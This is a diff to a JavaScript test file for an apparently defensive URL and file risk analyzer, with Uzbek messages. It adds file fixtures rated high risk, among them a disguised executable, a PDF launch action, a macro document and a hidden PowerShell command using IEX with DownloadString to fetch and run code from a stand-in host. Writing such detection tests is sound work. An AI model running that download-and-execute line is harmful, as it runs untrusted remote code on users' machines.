@@ -1,6 +1,7 @@
 // Ishga tushirish: node test.js
 const assert = require('assert');
-const { analyze } = require('./analyzer.js');
+const A = require('./analyzer.js');
+const { analyze } = A;
 
 const cases = [
   ['https://kun.uz', 'low'],
@@ -24,4 +25,26 @@ for (const [url, expected] of cases) {
 assert.strictEqual(analyze('').ok, false);
 assert.strictEqual(analyze('http://').ok, false);
 console.log(failed ? `${failed} ta test xato` : 'Hammasi o\'tdi');
-process.exit(failed ? 1 : 0);
+if (failed) process.exit(1);
+
+// ---- Fayl tahlili ----
+const { analyzeFile } = require('./analyzer.js');
+const enc = s => Uint8Array.from(Buffer.from(s, 'latin1'));
+const fileCases = [
+  ['hisobot.pdf.exe', enc('MZ\x90\x00' + 'x'.repeat(200) + 'UPX0'), 'high'],
+  ['rasm.jpg', enc('\xff\xd8\xff\xe0' + 'JFIF'.repeat(50)), 'low'],
+  ['invoice.pdf', enc('%PDF-1.7 /OpenAction /JavaScript (app.alert) /Launch'), 'high'],
+  ['photo.jpg', enc('MZ\x90\x00 this program cannot be run in DOS mode'), 'high'],
+  ['notes.txt', enc('Salom dunyo'), 'low'],
+  ['run.ps1', enc('powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA; IEX (New-Object Net.WebClient).DownloadString("http://x")'), 'high'],
+  ['shartnoma.docm', enc('PK\x03\x04' + '\x00'.repeat(26) + 'word/vbaProject.bin AutoOpen'), 'high'],
+];
+let ff = 0;
+for (const [name, bytes, expected] of fileCases) {
+  const r = A.combine([analyzeFile(bytes, name).checks]);
+  const ok = r.level === expected;
+  if (!ok) ff++;
+  console.log(`${ok ? 'OK  ' : 'FAIL'} ${String(r.score).padStart(3)} ${r.level.padEnd(6)} (kutilgan ${expected}) ${name}`);
+}
+if (ff) { console.log(`${ff} ta fayl testi xato`); process.exit(1); }
+console.log('Fayl testlari o\'tdi');
